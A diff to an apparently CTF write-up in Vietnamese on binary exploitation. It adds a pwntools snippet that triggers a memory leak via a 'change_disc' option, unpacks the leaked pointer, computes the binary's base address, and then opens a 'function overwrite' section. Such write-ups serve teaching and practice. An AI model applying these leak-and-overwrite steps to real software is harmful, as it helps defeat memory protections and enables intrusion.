@@ -526,6 +526,19 @@ p.sendafter(b'>',b'A'*80)
 
 <img width="700" height="300" alt="image" src="https://github.com/user-attachments/assets/779994be-7641-49c7-9df3-1172ff0c850b" />
 
-Bây giờ gọi lại `change_disc` để in ra dữ liệu leak binary
+<br><br>
+
+Bây giờ gọi lại `change_disc` để in ra dữ liệu leak binary:
+```py
+p.sendlineafter(b'>',b'4')
+p.recvuntil('A'*80)
+exe_leak=u64(p.recv(6)+b'\x00\x00')
+exe.address=exe_leak-0x47c0
+print(hex(exe_leak))
+```
+
+<img width="747" height="275" alt="image" src="https://github.com/user-attachments/assets/fa005aa8-3ee0-4a9d-a008-c69ac2b29387" />
+
+### 2. *function overwrite
 
 
